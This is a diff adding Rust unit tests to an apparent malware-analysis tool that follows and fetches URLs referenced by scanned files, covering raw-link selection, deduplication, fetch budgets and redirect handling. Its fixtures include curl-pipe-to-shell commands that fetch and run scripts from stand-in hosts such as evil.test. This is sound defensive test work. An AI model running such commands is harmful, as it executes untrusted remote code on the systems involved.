@@ -681,3 +681,212 @@ fn embedded_command_tokenization_handles_edge_cases_without_false_positives() {
     reference.evidence = "https://stage.example.test/curl".to_string();
     assert_eq!(client_user_agent(&reference), None);
 }
+
+#[test]
+fn code_host_blob_viewer_pages_are_skipped_while_raw_links_stay_fetchable() {
+    for html_page in [
+        "https://github.com/o/r/blob/main/install.sh",
+        "https://github.com/o/r/blob/main/Makefile",
+        "https://gitlab.com/o/r/-/blob/main/stage.py",
+        "https://example.test/blob/extensionless",
+    ] {
+        assert!(
+            !dropper(html_page),
+            "HTML blob page was accepted: {html_page}"
+        );
+    }
+    for raw_url in [
+        "https://github.com/o/r/blob/main/install.sh?raw=1",
+        "https://github.com/o/r/blob/main/install.sh?raw=true",
+        "https://github.com/o/r/raw/main/install.sh",
+        "https://raw.githubusercontent.com/o/r/main/install.sh",
+        "https://gitlab.com/o/r/-/raw/main/stage.py",
+        "https://v17.next.forgejo.org/logical/agent/raw/branch/master/dataset.pkl",
+    ] {
+        assert!(dropper(raw_url), "raw download URL was rejected: {raw_url}");
+    }
+}
+
+#[test]
+fn url_work_keys_normalize_case_default_port_and_fragment() {
+    let a = url_ref("https://Stage.Example.Test:443/a/b.sh#section-1");
+    let b = url_ref("https://stage.example.test/a/b.sh#section-2");
+    let c = url_ref("https://stage.example.test/a/b.sh");
+    assert_eq!(fetch_work_key(&a), fetch_work_key(&b));
+    assert_eq!(fetch_work_key(&b), fetch_work_key(&c));
+
+    // Selecting all three deduplicates down to a single fetch.
+    let sha = "e".repeat(64);
+    let report = report_of(&serde_json::json!([{
+        "id": 0, "path": "script.sh", "depth": 0, "file_type": "shell",
+        "sha256": sha, "size": 64u64
+    }]));
+    let resources: &'static Resources = Box::leak(Box::new(Resources {
+        net: Box::new(super::offline::Offline),
+        cache: super::offline::cache(),
+    }));
+    let policy = FetchPolicy::parse_follow("references").unwrap();
+    let mut session = FetchSession::new(&report, &[], resources, Follow::quiet(policy), None);
+    let mut dropped = 0;
+    let selected = session.select(&sha, vec![a, b, c], &mut dropped);
+    assert_eq!(selected.len(), 1);
+}
+
+#[test]
+fn explicit_downloader_urls_win_url_budget_over_incidental_bare_urls() {
+    use fletch::fetch::{Fetch, Fetched, Request};
+    use std::sync::{Arc, Mutex};
+
+    struct RecordingFetch(Arc<Mutex<Vec<String>>>);
+    impl Fetch for RecordingFetch {
+        fn send(&self, request: &Request<'_>) -> Result<Fetched, FetchError> {
+            self.0.lock().unwrap().push(request.url.to_owned());
+            Ok(Fetched {
+                bytes: b"ok".to_vec(),
+                final_url: request.url.to_owned(),
+                status: 200,
+                headers: Vec::new(),
+                redirects: Vec::new(),
+            })
+        }
+    }
+
+    let sha = "f".repeat(64);
+    let mut report = report_of(&serde_json::json!([{
+        "id": 0, "path": "loader.sh", "depth": 0, "file_type": "shell",
+        "sha256": sha, "size": 256u64
+    }]));
+    let fetched = Arc::new(Mutex::new(Vec::new()));
+    let resources: &'static Resources = Box::leak(Box::new(Resources {
+        net: Box::new(RecordingFetch(Arc::clone(&fetched))),
+        cache: super::offline::cache(),
+    }));
+    let policy = FetchPolicy {
+        max_url_fetches: 2,
+        ..FetchPolicy::parse_follow("references").unwrap()
+    };
+
+    let mut bare1 = url_ref("https://bare.test/a.bin");
+    bare1.source = "string".into();
+    let mut bare2 = url_ref("https://bare.test/b.bin");
+    bare2.source = "string".into();
+    let mut bare3 = url_ref("https://bare.test/c.bin");
+    bare3.source = "string".into();
+    let mut pipe = url_ref("https://evil.test/stage.sh");
+    pipe.evidence = "curl -fsSL https://evil.test/stage.sh | sh".into();
+    let mut redir = url_ref("https://evil.test/final.bin");
+    redir.source = REDIRECT_DESTINATION_SOURCE.into();
+
+    let mut session = FetchSession::new(&report, &[], resources, Follow::quiet(policy), None);
+    session.run(
+        &mut report,
+        vec![(sha, vec![bare1, bare2, bare3, pipe, redir])],
+    );
+
+    let requested = fetched.lock().unwrap().clone();
+    assert_eq!(requested.len(), 2, "budget cap is 2: {requested:?}");
+    assert!(requested.contains(&"https://evil.test/final.bin".to_string()));
+    assert!(requested.contains(&"https://evil.test/stage.sh".to_string()));
+}
+
+#[test]
+fn redirect_final_url_is_recorded_in_seen_to_prevent_refetch() {
+    use fletch::fetch::{Fetch, Fetched, Request};
+    use std::sync::Arc;
+    use std::sync::atomic::{AtomicUsize, Ordering};
+
+    struct RedirectingFetch(Arc<AtomicUsize>);
+    impl Fetch for RedirectingFetch {
+        fn send(&self, _request: &Request<'_>) -> Result<Fetched, FetchError> {
+            self.0.fetch_add(1, Ordering::SeqCst);
+            Ok(Fetched {
+                bytes: b"curl -fsSL https://cdn.evil.test/stage.sh | sh\n".to_vec(),
+                final_url: "https://cdn.evil.test/stage.sh".to_string(),
+                status: 200,
+                headers: Vec::new(),
+                redirects: vec!["https://short.evil.test/x.sh".to_string()],
+            })
+        }
+    }
+
+    let sha = "1".repeat(64);
+    let mut report = report_of(&serde_json::json!([{
+        "id": 0, "path": "drop.sh", "depth": 0, "file_type": "shell",
+        "sha256": sha, "size": 64u64
+    }]));
+    let requests = Arc::new(AtomicUsize::new(0));
+    let resources: &'static Resources = Box::leak(Box::new(Resources {
+        net: Box::new(RedirectingFetch(Arc::clone(&requests))),
+        cache: super::offline::cache(),
+    }));
+    let policy = FetchPolicy {
+        depth: 2,
+        ..FetchPolicy::parse_follow("references").unwrap()
+    };
+    let mut session = FetchSession::new(&report, &[], resources, Follow::quiet(policy), None);
+    session.run(
+        &mut report,
+        vec![(sha, vec![url_ref("https://short.evil.test/x.sh")])],
+    );
+    assert_eq!(
+        requests.load(Ordering::SeqCst),
+        1,
+        "payload naming its own redirect final_url must not be refetched"
+    );
+}
+
+#[test]
+fn high_intent_sources_follow_raw_txt_payloads_while_ordinary_files_skip_them() {
+    let raw_gh = "https://raw.githubusercontent.com/attacker/repo/main/payload.txt";
+    let raw_forgejo = "https://v17.next.forgejo.org/o/r/raw/branch/master/stage.txt";
+    let ordinary_txt = "https://example.test/docs/README.txt";
+
+    let high_sha = "2".repeat(64);
+    let low_sha = "3".repeat(64);
+    let report = report_of(&serde_json::json!([
+        { "id": 0, "path": "pkg.tar.gz", "depth": 0, "file_type": "tar",
+          "sha256": "0".repeat(64), "size": 1024u64 },
+        { "id": 1, "parent_id": 0, "path": "pkg.tar.gz!!cdn.py", "depth": 1,
+          "file_type": "python", "sha256": high_sha, "size": 120u64,
+          "findings": [
+              { "id": "micro-behaviors/communications/http/get/library-call::requests-get" },
+              { "id": "micro-behaviors/data/serialize/unsafe::pickle-loads" }
+          ] },
+        { "id": 2, "parent_id": 0, "path": "pkg.tar.gz!!notes.py", "depth": 1,
+          "file_type": "python", "sha256": low_sha, "size": 60u64 }
+    ]));
+    let resources: &'static Resources = Box::leak(Box::new(Resources {
+        net: Box::new(super::offline::Offline),
+        cache: super::offline::cache(),
+    }));
+    let policy = FetchPolicy::parse_follow("references").unwrap();
+    let mut session = FetchSession::new(&report, &[], resources, Follow::quiet(policy), None);
+
+    let mut dropped = 0;
+    let high_selected = session.select(
+        &high_sha,
+        vec![url_ref(raw_gh), url_ref(raw_forgejo), url_ref(ordinary_txt)],
+        &mut dropped,
+    );
+    let high_urls: Vec<&str> = high_selected.iter().map(locator).collect();
+    assert_eq!(high_urls, [raw_gh, raw_forgejo]);
+
+    let low_selected = session.select(
+        &low_sha,
+        vec![url_ref(
+            "https://raw.githubusercontent.com/other/repo/main/other.txt",
+        )],
+        &mut dropped,
+    );
+    assert!(low_selected.is_empty());
+}
+
+#[test]
+fn redirect_destinations_fast_rejects_binaries_and_handles_bom_html() {
+    assert!(redirect_destinations(b"\x7fELF\x02\x01\x01\x00<html><meta http-equiv=refresh content='0;url=https://a.test/x'>").is_empty());
+    let bom_html = b"\xEF\xBB\xBF  \n<!DOCTYPE html><meta http-equiv=refresh content=\"0;url=https://bom.test/stage.sh\">";
+    assert_eq!(
+        redirect_destinations(bom_html),
+        ["https://bom.test/stage.sh"]
+    );
+}
